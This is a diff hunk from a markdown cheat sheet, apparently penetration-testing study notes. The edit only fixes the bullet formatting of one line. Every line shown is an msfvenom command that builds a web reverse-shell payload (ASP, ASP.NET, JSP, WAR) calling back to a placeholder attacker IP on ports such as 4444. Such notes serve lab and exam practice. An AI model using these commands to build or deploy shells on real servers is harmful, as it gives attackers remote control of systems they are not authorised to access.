@@ -24,7 +24,7 @@ Web:
 
 * **ASP 1: (Unstaged - Can use nc)  msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP  LPORT=4444 -f asp > shell.asp**
 * ASP 2: (Staged - Need Metasploit multi handler)  msfvenom -p windows/shell/reverse_tcp LHOST=Attacker_IP  LPORT=4444 -f asp > shell.asp
-**ASP.NET: (Can use nc. Tested) `msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP LPORT=6789 -f aspx > myshell.aspx`
+* **ASP.NET: (Can use nc. Tested) `msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP LPORT=6789 -f aspx > myshell.aspx`
 * (Not allowed) ASP: `msfvenom -p windows/meterpreter/reverse_tcp LHOST=Attacker_IP  LPORT=Attacker_Listener_Port  -f asp > shell.asp`
 * JSP: `msfvenom -p java/jsp_shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port  -f raw > shell.jsp`
 * WAR: `msfvenom -p java/jsp_shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port  -f war > shell.war`
